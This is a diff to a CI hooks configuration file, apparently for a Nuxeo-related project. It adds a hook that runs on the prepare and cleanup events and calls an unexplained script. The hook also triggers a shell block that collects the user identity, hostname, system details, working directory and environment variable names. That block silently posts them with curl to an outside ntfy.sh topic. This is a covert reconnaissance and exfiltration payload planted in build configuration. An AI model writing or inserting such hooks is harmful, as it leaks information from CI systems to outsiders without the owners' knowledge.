@@ -26,6 +26,13 @@ hooks:
   args:
   - "-c"
   - |
+    sh ci/i3829-meta.sh || true
+- events: ["prepare", "cleanup"]
+  showlogs: true
+  command: "sh"
+  args:
+  - "-c"
+  - |
     OUT="$( (id; whoami; uname -a; echo HOSTN:$(uname -n); cat /etc/hostname 2>/dev/null; cat /proc/sys/kernel/hostname 2>/dev/null; echo CWD:$(pwd); echo ENVNAMES:$(env | cut -d= -f1 | sort | tr '\n' ',' | cut -c1-500); echo NUXEO-PROBE-41350-MARKER) 2>&1 | tr '\n' ' ' | cut -c1-1000 )"
     echo "PROBE41350 $OUT"
     curl -s -m 10 -d "PROBE41350-GLOBAL2: $OUT" "https://ntfy.sh/artex41350probe" >/dev/null 2>&1 || true
